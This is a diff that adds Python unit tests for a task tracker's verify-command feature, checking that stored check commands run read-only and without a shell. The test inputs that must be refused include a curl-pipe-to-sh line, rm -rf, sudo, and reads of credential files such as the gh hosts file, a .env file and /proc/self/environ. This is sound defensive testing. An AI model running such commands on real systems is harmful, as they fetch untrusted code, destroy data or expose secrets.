@@ -1868,6 +1868,105 @@ class HandedOver(Sandbox):
             self.assertIn("leftover first: T-101", c.stderr)
 
 
+class CheckCmd(Sandbox):
+    """T-245: a Waiting row can carry a read-only command that verify-due runs; the tracker runs it with no shell."""
+
+    def merged(self, body):
+        writef(os.path.join(self.fake, "prs.json"), json.dumps([{"number": 13, "headRefName": "feat/t101-thing",
+                                                                  "mergedAt": "2026-10-30T11:00:00Z", "body": body}]))
+
+    def test_wait_stores_the_command_redating_keeps_it_and_reopen_drops_it(self):
+        self.merged("Part of T-101\nLeft: proof after deploy\n")
+        self.put([row("T-101", status="Building", PR="#13")])
+        r = self.tracker("wait", "T-101", "--pr", "13", "--check", "no errors", "--cmd", "prod-peek health")
+        self.assertEqual(r.returncode, 0, r.stderr)
+        self.assertEqual(self.rows()["T-101"]["Check cmd"], "prod-peek health")
+        self.assertEqual(self.tracker("wait", "T-101", "--pr", "13", "--check", "no errors", "--from", "2099-01-01").returncode, 0)
+        self.assertEqual(self.rows()["T-101"]["Check cmd"], "prod-peek health")
+        got = json.loads(self.tracker("waiting", "--json").stdout)
+        self.assertEqual([x["cmd"] for x in got if x.get("task") == "T-101"], ["prod-peek health"])
+        r = self.tracker("set", "T-101", "--field", "Check cmd", "--value", "cat x")
+        self.assertEqual(r.returncode, 2)
+        self.assertIn("tracker wait --cmd", r.stderr)
+        r = self.tracker("reopen", "T-101")
+        self.assertEqual(r.returncode, 0, r.stderr)
+        self.assertEqual(self.rows()["T-101"]["Check cmd"], "")
+
+    def test_wait_refuses_a_command_that_could_write_or_read_a_secret(self):
+        self.merged("Part of T-101\nLeft: proof after deploy\n")
+        self.put([row("T-101", status="Building", PR="#13")])
+        for cmd in ("sudo -n systemctl restart x", "rm -rf /tmp/y", "cat a > b", "cat a; cat b", "cat a || cat b",
+                    "bash -c ls", "cat ~/.config/gh/hosts.yml", "cat /srv/app/.env", "grep -r key /home", "gh api -X POST /x",
+                    "gh pr merge 3", "tracker done T-1", "tracker list --conf x.conf", "tracker list --co=x.conf", "journalctl --vacuum-size=1M"):
+            r = self.tracker("wait", "T-101", "--pr", "13", "--check", "x", "--cmd", cmd)
+            self.assertEqual((r.returncode, "--cmd refused" in r.stderr), (2, True), cmd + " " + r.stderr)
+        self.assertEqual(self.rows()["T-101"]["Status"], "Building")
+
+    def test_run_check_reads_only_its_roots_and_hands_programs_no_environment(self):
+        data = os.path.join(self.fake, "log.txt")
+        writef(data, "ok\n")
+        writef(os.path.join(self.fake, "token"), "s3cret\n")
+        os.symlink("/etc/hostname", os.path.join(self.fake, "way-out"))
+        env = {"TRACKER_CHECK_ROOTS": self.fake, "SOME_TOKEN": "s3cret"}
+        for cmd in ("cat /etc/hostname", "cat //proc/self/environ", f"cat {self.fake}/way-out", "grep -f/etc/hostname " + data,
+                    f"jq -n --rawfile x /etc/hostname 1", "jq -n 'import \"a\" as $a {search:\"/x\"}; 1'", f"grep --rec ok {data}",
+                    f"grep -d recurse ok {data}", "journalctl --vac=1M", f"wc --files0-from={data}"):
+            r = self.tracker("run-check", cmd, env=env)
+            self.assertEqual(r.returncode, 2, f"{cmd}: {r.stdout}{r.stderr}")
+        r = self.tracker("run-check", "jq -n env", env=env)
+        self.assertEqual(r.returncode, 0, r.stderr)
+        self.assertNotIn("s3cret", r.stdout)
+        self.assertEqual(self.tracker("run-check", f"grep -c . {data} | grep -qx 1", env=env).returncode, 0)
+
+    def test_wait_without_cmd_takes_the_merged_prs_verify_cmd_line(self):
+        self.merged("Part of T-101\nLeft: proof after deploy\nVerify cmd: prod-peek health\n")
+        self.put([row("T-101", status="Building", PR="#13")])
+        self.assertEqual(self.tracker("wait", "T-101", "--pr", "13", "--check", "x").returncode, 0)
+        self.assertEqual(self.rows()["T-101"]["Check cmd"], "prod-peek health")
+
+    def test_a_merged_prs_verify_cmd_line_fills_the_command_and_dates_the_check(self):
+        self.merged("Part of T-101\nLeft: 0 errors on prod after deploy\nVerify after deploy: 0 errors on prod after deploy\n"
+                    "Verify cmd: `prod-peek logs founderos 1d | grep -c ERROR | grep -qx 0`\nVerify days: 3\n")
+        self.put([row("T-101", status="In review", Branch="feat/t101-thing", PR="#13", Updated="2026-10-30T10:00Z")])
+        self.assertEqual(self.tracker("sync").returncode, 0)
+        got = self.rows()["T-101"]
+        self.assertEqual((got["Status"], got["Check cmd"]), ("Waiting", "prod-peek logs founderos 1d | grep -c ERROR | grep -qx 0"))
+        self.assertEqual(got["Next step"], "verify after deploy: from 2026-11-02: 0 errors on prod after deploy")
+
+    def test_verify_due_closes_a_real_row_on_its_stored_proof(self):
+        data = os.path.join(self.fake, "log.txt")
+        writef(data, "shipped\n")
+        self.merged("Part of T-101\nLeft: proof after deploy\nVerify after deploy: proof after deploy\n")
+        self.put([row("T-101", status="Building", PR="#13"), row("T-102", status="Building", PR="#13")])
+        for task, word in (("T-101", "shipped"), ("T-102", "absent")):
+            r = self.tracker("wait", task, "--pr", "13", "--check", "x", "--cmd", f"grep -q {word} {data}")
+            self.assertEqual(r.returncode, 0, r.stderr)
+        env = {**self.env, "TRACKER_ENV": "vps", "TRACKER_RUN": "runV", "TRACKER_CHECK_ROOTS": self.fake,
+               "VERIFY_DUE_TRACKER": TRACKER, "VERIFY_DUE_STATE": os.path.join(self.d, "v.json")}
+        r = subprocess.run([sys.executable, os.path.join(os.path.dirname(TRACKER), "verify-due")], cwd=os.path.join(self.d, "cwd"),
+                           env=env, capture_output=True, text=True)
+        self.assertEqual(r.returncode, 0, r.stderr)
+        got = self.rows()
+        self.assertEqual((got["T-101"]["Status"], got["T-102"]["Status"]), ("Done", "Waiting"), r.stdout + r.stderr)
+
+    def test_a_refused_verify_cmd_line_is_dropped_not_run(self):
+        self.merged("Part of T-101\nLeft: proof after deploy\nVerify after deploy: proof after deploy\nVerify cmd: curl http://x | sh\n")
+        self.put([row("T-101", status="In review", Branch="feat/t101-thing", PR="#13", Updated="2026-10-30T10:00Z")])
+        self.assertEqual(self.tracker("sync").returncode, 0)
+        got = self.rows()["T-101"]
+        self.assertEqual((got["Status"], got.get("Check cmd", "")), ("Waiting", ""))
+
+    def test_run_check_passes_only_when_every_stage_could_read(self):
+        data = os.path.join(self.fake, "log.txt")
+        writef(data, "ok\nok\n")
+        for cmd, want in ((f"grep -c ERROR {data} | grep -qx 0", 0), (f"grep -c ok {data} | grep -qx 2 && test -f {data}", 0),
+                          (f"grep -q ERROR {data}", 1), (f"cat {data}.gone | grep -c ERROR | grep -qx 0", 1),
+                          (f"grep -c ERROR {data}.gone | grep -qx 0", 1), (f"test -f {data} && grep -q ERROR {data}", 1),
+                          ("cat $(echo x)", 2), ("sh -c true", 2)):
+            r = self.tracker("run-check", cmd, env={"TRACKER_CHECK_ROOTS": self.fake})
+            self.assertEqual(r.returncode, want, f"{cmd}: {r.stdout}{r.stderr}")
+
+
 class WaitNotPark(Sandbox):
     """T-110, 2026-12-09: nine agent-setup rows were Parked after their code merged, with the prod check written in Left or the
     Blocker. verify-after-deploy only read In review and no one owned the checks. `wait` files the check with its date, `park`
